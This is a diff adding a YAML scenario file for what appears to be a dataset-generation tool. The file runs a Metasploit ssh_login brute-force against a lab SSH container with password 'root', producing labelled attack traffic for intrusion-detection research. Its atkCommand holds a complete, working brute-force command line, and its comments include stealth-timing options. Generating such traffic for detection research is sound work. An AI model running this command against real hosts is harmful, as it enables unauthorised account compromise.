@@ -1,0 +1,73 @@
+type: single-target
+# SSH brute-force with Metasploit's `auxiliary/scanner/ssh/ssh_login` module. This uses Ruby's
+# net-ssh library -- a distinct SSH implementation from hydra (libssh), medusa/nmap-nse (libssh2),
+# patator (paramiko), ncrack (own engine) and the raw OpenSSH client, so it adds a sixth distinct
+# wire fingerprint. It also carries high external validity: Metasploit-generated SSH traffic is
+# heavily represented in real attacks and public NIDS datasets. The official
+# `metasploitframework/metasploit-framework` image (Alpine-based) ships msfconsole prebuilt, so no
+# runtime install is needed -- but it is a LARGE image and msfconsole is slow to start, so the first
+# run spends a while on image pull + framework init before any packets fly. GOTCHA: msfconsole is
+# NOT on PATH in this image (it lives at /usr/src/metasploit-framework/msfconsole and the image
+# relies on its WORKDIR+entrypoint), so under ConCap's `/bin/sh -c` it must be called by absolute
+# path or the attack exits 127. We drive it headlessly
+# with `-q -x` (run these console commands, then exit). The tiny inline PASS_FILE ends with the
+# target's real password ("root"); STOP_ON_SUCCESS makes the module stop after the first valid
+# credential. On success ssh_login opens an SSH session (realistic post-auth channel), which makes a
+# bare `exit` prompt "type exit -y to exit anyway"; we use `exit -y` so msfconsole terminates
+# deterministically and returns 0 -> ConCap marks the scenario successful and runs flow extraction
+# (no `partial-` artifacts). Set `CreateSession false` instead if you want auth-only traffic.
+attacker:
+  name: metasploit
+  image: metasploitframework/metasploit-framework:latest
+  # $TARGET_IP is a real env var (expanded by /bin/sh before msfconsole sees the -x string).
+  # Wordlist knobs (in the awk below): N = number of password guesses generated; K = which line
+  # holds the real password ("root"), so the tool cracks at attempt K. Set K > N to never crack.
+  atkCommand: >-
+    awk -v n=50 -v k=20 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    /usr/src/metasploit-framework/msfconsole -q -x "use auxiliary/scanner/ssh/ssh_login;
+    set RHOSTS $TARGET_IP; set RPORT 22; set USERNAME root; set PASS_FILE /tmp/wl.txt;
+    set STOP_ON_SUCCESS true; set BLANK_PASSWORDS false; set ANONYMOUS_LOGIN false;
+    set THREADS 4; set VERBOSE true; run; exit -y"
+  # atkTime omitted on purpose: msfconsole runs the module then `exit`s 0. With a LARGE PASS_FILE add
+  # e.g. `atkTime: 600s` -- but ConCap prepends `timeout <atkTime>` which binds only the FIRST
+  # command in the `&&` chain (here the `printf`), so to hard-cap the brute force itself wrap the
+  # whole command in `sh -c "..."`. Give msfconsole generous startup headroom regardless.
+  #
+  # ---- TUNING KNOBS (documented; not applied here) ----
+  #   All set as msfconsole datastore options inside the `-x "..."` string.
+  #   Concurrency / threads: `set THREADS N`.
+  #   Inter-attempt delay / timing (stealth): `set BRUTEFORCE_SPEED 0-5` (0 = slowest/stealthiest,
+  #     5 = fastest, default 5).
+  #   Post-auth behavior: `set CreateSession false` = verify creds only, no SSH session channel
+  #     (fewer flows); `true` (default) opens a session on success -- the reason this scenario shows
+  #     8 flows. `set STOP_ON_SUCCESS true` (set) stops after the first valid credential.
+  #   Connection reuse / persistence: net-ssh opens a FRESH connection per credential -- no
+  #     connection-reuse knob; concurrency (`THREADS`) is the only flow-count lever.
+  cpuRequest: 500m
+  memRequest: 1Gi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04   # OpenSSH on port 22; root password is "root"
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-metasploit"
